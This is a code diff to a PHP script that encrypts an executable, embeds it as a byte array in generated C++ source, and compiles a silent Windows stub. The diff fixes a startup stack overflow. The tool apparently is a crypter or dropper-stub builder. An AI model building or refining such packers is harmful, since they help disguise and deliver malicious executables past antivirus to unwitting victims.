@@ -446,9 +446,12 @@ if (isset($_POST['dlstub'])) {
         
         SaveToFile("Step 3: Encrypted exe data. Original size: $exeSize bytes");
         
-        // Generate std::vector<uint8_t> initialization with encrypted data
+        // Generate raw byte array + vector built from that range. A plain
+        // `const std::vector<uint8_t> x = {...}` makes gcc materialise a
+        // multi-megabyte initializer_list copy on the STACK at startup, which
+        // overflows the default 2 MB stack before main() runs (0xC00000FD).
         $bytes = unpack('C*', $encryptedData);
-        $vectorCode = "const std::vector<uint8_t> embedded_exe_data = {\n";
+        $vectorCode = "static const unsigned char embedded_exe_raw[] = {\n";
         $lineCount = 0;
         foreach ($bytes as $byte) {
             if ($lineCount % 16 == 0) {
@@ -469,6 +472,7 @@ if (isset($_POST['dlstub'])) {
             $vectorCode .= "\n";
         }
         $vectorCode .= "};\n";
+        $vectorCode .= "const std::vector<uint8_t> embedded_exe_data(embedded_exe_raw, embedded_exe_raw + sizeof(embedded_exe_raw));\n";
         
         SaveToFile("Step 3: Generated encrypted vector code. Size: " . strlen($vectorCode) . " bytes");
                 
@@ -722,7 +726,7 @@ if (isset($_POST['dlstub'])) {
         // must come from the driver: debug builds get a real console, release stays silent.
         $subsystemFlag = $DEBUG_MODE ? '-mconsole' : '-mwindows';
         SaveToFile("Subsystem flag: $subsystemFlag");
-        $command = "$compiler -std=c++17 -O2 -s -static $subsystemFlag -DUNICODE -D_UNICODE -I" . escapeshellarg($mingwInclude) . " -L" . escapeshellarg($mingwLib) . " -o $outputFileEscaped $inputFile $resourceFileEscaped 2>&1";
+        $command = "$compiler -std=c++17 -O2 -s -static $subsystemFlag -Wl,--stack,16777216 -DUNICODE -D_UNICODE -I" . escapeshellarg($mingwInclude) . " -L" . escapeshellarg($mingwLib) . " -o $outputFileEscaped $inputFile $resourceFileEscaped 2>&1";
         
         exec($command, $output, $returnVar);
         
